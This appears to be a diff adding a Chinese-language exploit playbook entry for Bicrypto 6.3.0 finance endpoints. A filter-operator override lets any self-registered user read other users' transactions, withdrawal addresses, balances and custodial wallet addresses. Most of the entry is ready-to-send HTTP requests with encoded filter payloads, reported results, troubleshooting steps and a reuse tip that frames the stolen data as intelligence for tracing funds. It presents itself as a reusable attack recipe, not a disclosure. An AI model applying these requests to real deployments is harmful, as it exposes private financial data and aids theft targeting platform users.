@@ -1,0 +1,65 @@
+# Bicrypto finance 交易/钱包接口 filter operator 覆盖归属条件 → 水平读取全平台交易流水与托管钱包地址
+
+## 根因（源码）
+通用查询工具 getFiltered（backend/dist/src/utils/query.js，源码取自 GitHub vghuyf277-pixel/bicryptov6 main 分支 backend/dist，版本 6.3.0 与现网一致）：
+`whereClause = {...where}` 合并固定归属条件后，`Object.entries(directFilters).forEach(... whereClause[key] = {[op]: value})` 直接用 filter 中带 operator/value 的对象**覆盖**同名字段。因此任何把固定 where.userId 传入 getFiltered 的列表路由，普通用户都能用 filter 参数反转/改写归属条件。
+
+同根因姊妹条目：`bicrypto-support-ticket-idor-agent-takeover-filter-operator`（工单接口 /api/user/support/ticket 的越权三连）。本条覆盖 finance 域资金数据面，两处独立实测验证。
+
+## 前置条件
+- 任意可注册账号：注册即发 sessionId，无需邮箱验证，roleId=55 普通用户即可
+- 登录后 Cookie: `sessionId=<值>`
+- 自己的 user.id（notEqual 排除自身用；equal 定向时填目标他人 userId）
+
+## ① 基线确认（归属限制存在）
+```
+GET /api/finance/transaction?perPage=5 HTTP/1.1
+Host: <TARGET>
+Cookie: sessionId=<A会话>
+```
+→ 200 {"items":[],"pagination":{"totalItems":0,"currentPage":1,"perPage":5,"totalPages":0}}
+（无 filter 只回本人 0 条，说明服务端固定 where.userId 在生效）
+
+## ② 全量水平读交易流水（notEqual 排除自己）
+filter 原文：{"userId":{"operator":"notEqual","value":"<自己id>"}}（URL 编码后拼 query）
+```
+GET /api/finance/transaction?perPage=100&filter=%7B%22userId%22%3A%7B%22operator%22%3A%22notEqual%22%2C%22value%22%3A%22%3C%E8%87%AA%E5%B7%B1id%3E%22%7D%7D HTTP/1.1
+Host: <TARGET>
+Cookie: sessionId=<A会话>
+```
+→ 200 items 为全平台他人交易：id / userId / type(DEPOSIT|PAYMENT|WITHDRAW) / amount / referenceId(充值链上 txid) / metadata(currency…) / 提现 toAddress / beforeBalance、afterBalance。
+实测 totalItems=77006（totalPages=771）。双账号交叉验证：A、B 各自排除自身，均读到对方与第三方记录。
+
+## ③ 精确定向读他人（equal）
+filter 原文：{"userId":{"operator":"equal","value":"<目标他人userId>"}}
+```
+GET /api/finance/transaction?perPage=2&filter=%7B%22userId%22%3A%7B%22operator%22%3A%22equal%22%2C%22value%22%3A%22%3C%E4%BB%96%E4%BA%BAuserId%3E%22%7D%7D HTTP/1.1
+Host: <TARGET>
+Cookie: sessionId=<A会话>
+```
+→ 200 只返回该用户交易（实测他人 PAYMENT amount=99.58），证明可指定任意 userId 定向拉取。
+
+## ④ 他人钱包与托管地址
+同②的 filter 打钱包列表：
+```
+GET /api/finance/wallet?perPage=100&filter=<同② URL编码 JSON> HTTP/1.1
+Host: <TARGET>
+Cookie: sessionId=<A会话>
+```
+→ 200 totalItems=572，items 含 16 个他人 userId 的钱包：type(SPOT|ECO) / currency / balance / address（托管地址 JSON 原文，如 {"address":"0x77f8a3382cb2062a1cc43080802608169fbf9fa8",...}）。
+无 filter 基线仅返回自己的钱包。
+
+## 判据
+- 交易：无 filter 基线 totalItems=0 → 加 filter 返回全量（77006）或 equal 指定他人有记录 = 覆盖生效。
+- 钱包：无 filter 仅自己 → 加 filter 返回他人钱包（含 address 原文）= 覆盖生效。
+
+## 阴性对照
+- 匿名无 Cookie：GET /api/finance/transaction?perPage=2 → 401 {"message":"Authentication Required: Missing session ID","statusCode":401}。接口需要登录会话，但越权只需任意自注册普通号。
+
+## 失败常见原因
+- filter 不生效仍只回自己：filter 必须是 URL 编码 JSON，且字段值为 {"operator":..,"value":..} 结构；直接传字符串值会被当普通等值过滤，不会覆盖固定 where.userId。
+- 401：Cookie 失效，重新注册/登录拿 sessionId。
+- 原语逐路由生效：按 {id,userId} 查询的详情端点有归属校验（回 404），优先打列表端点；其他支持 getFiltered 的 /api/** 列表路由可按同法逐个试（工单面已验证，见姊妹条目）。
+
+## 复用提示
+发现 Bicrypto 部署后：自注册普通号 → 本条（finance 交易/钱包）与 `bicrypto-support-ticket-idor-agent-takeover-filter-operator`（工单）同一 getFiltered 覆盖原语，均可直接套用；finance 面产出的他人提现 toAddress / 托管地址 / 余额是出金链路还原与资金面评估的直接情报。
